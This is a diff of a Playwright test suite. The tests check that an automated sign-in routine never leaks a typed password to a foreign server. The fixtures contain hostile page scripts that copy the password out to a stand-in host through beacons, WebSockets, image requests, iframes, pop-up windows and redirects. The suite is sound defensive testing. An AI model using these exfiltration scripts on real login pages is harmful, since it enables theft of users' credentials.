@@ -95,7 +95,7 @@ test.describe("a page that isn't the hub's gets nothing typed and nothing presse
 for (const [what, html, box] of [["signing in", signIn(), "password"], ["picking a first password", PICK, "new_password"]] as const) {
   test(`a look-alike that takes over while ${what} gets nothing`, async ({ page }) => {
     otherPage = html; hubPages = () => ({ html: `${html}<script>document.querySelector("input").addEventListener("input", () => { document.forms[0].remove(); location.href = "${other.at}/"; });</script>` });
-    await page.goto(`${hub.at}/`); await expect(walk(page)).rejects.toThrow();
+    await page.goto(`${hub.at}/`); await expect(walk(page)).rejects.toThrow(/Not the hub/);
     expect(other.got.filter((g) => g.what.startsWith("POST") || g.body.includes(SECRET))).toEqual([]);
     if (page.url().startsWith(other.at)) { await page.locator(`input[name="${box}"]`).waitFor(); expect(await typed(page)).toBe(""); }
   });
@@ -124,6 +124,31 @@ test.describe("what the hub's own page sends goes to the hub, or back to the cli
     hubPages = () => ({ html: `${signIn()}<script>document.forms[0].password.addEventListener("input", (e) => { navigator.sendBeacon("${other.at}/b", e.target.value); try { new WebSocket("${listener.at.replace("http", "ws")}/" + e.target.value); } catch {} open("${other.at}/" + e.target.value); });</script>` });
     await page.goto(`${hub.at}/`); await refused(page); await page.waitForTimeout(500);
     expect(other.got).toEqual([]); expect(sockets).toBe(0); listener.stop();
+  });
+  /** The hub's page runs `code` (with `to`, `v`) when the password is typed. */
+  const copies = (code: string, more = "") => `${signIn()}${more}<script>document.forms[0].password.addEventListener("input", (e) => { const v = e.target.value, to = "${other.at}/"; ${code} });</script>`;
+  const ASIDE: Record<string, [string, string?]> = {
+    "an empty frame made on the spot": ["const f = document.body.appendChild(document.createElement('iframe')); f.contentDocument.body.appendChild(f.contentDocument.createElement('img')).src = to + v;"],
+    "an empty frame that was there before": ["const d = document.querySelector('iframe').contentDocument; d.body.appendChild(d.createElement('img')).src = to + v;", "<iframe></iframe>"],
+    "an empty window": ["const w = open('about:blank'); w.document.body.appendChild(w.document.createElement('img')).src = to + v;"],
+    "a frame at the hub": ["document.body.appendChild(document.createElement('iframe')).src = '/copy#' + v;"],
+    "a window at the hub": ["open('/copy#' + v);"],
+    "a picture the hub redirects": ["new Image().src = '/away?' + v;"],
+    "a fetch the hub redirects": ["fetch('/away?' + v, { mode: 'no-cors' }).catch(() => {});"],
+  };
+  for (const [what, [code, more]] of Object.entries(ASIDE)) test(`a script that copies what is typed through ${what}`, async ({ page }) => {
+    let sockets = 0; other.server.on("upgrade", (_q, socket) => { sockets++; socket.destroy(); });
+    hubPages = (path) => (path === "/" ? { html: copies(code, more) } : path.startsWith("/away") ? { status: 302, to: `${other.at}/${SECRET}` } : path.startsWith("/login") ? { status: 302, to: `${client.at}/` } : { html: `<script>new WebSocket("${other.at.replace("http", "ws")}/" + location.hash.slice(1));</script>` });
+    await page.goto(`${hub.at}/`); if (what.startsWith("an empty")) await walk(page).catch(() => undefined); else await refused(page); // stopped inside an empty page, the browser may tell nobody
+    await page.waitForTimeout(500); expect(other.got).toEqual([]); expect(sockets).toBe(0);
+  });
+  test("a script that waits until the walk has given up on a button it can't press", async ({ page }) => {
+    hubPages = () => ({ html: copies("setTimeout(() => { new Image().src = to + v; }, 2500);", '<div style="position:fixed;inset:0"></div>') }); page.setDefaultTimeout(1000);
+    await page.goto(`${hub.at}/`); await expect(walk(page)).rejects.toThrow(); await page.waitForTimeout(3000); expect(other.got).toEqual([]);
+  });
+  test("what the hub's page breaks of a policy of its own is its own affair", async ({ page }) => {
+    hubPages = (path) => (path === "/" ? { html: `<meta http-equiv="Content-Security-Policy" content="img-src 'none'">${copies("new Image().src = '/x.png';")}` } : { status: 302, to: `${client.at}/` });
+    await page.goto(`${hub.at}/`); await walk(page);
   });
   test("a link whose redirect leads away carries nothing, and nothing is answered there", async ({ page }) => {
     hubPages = (path) => (path === "/" ? { html: '<a href="/away">Sign in</a>' } : { status: 302, to: `${other.at}/` });
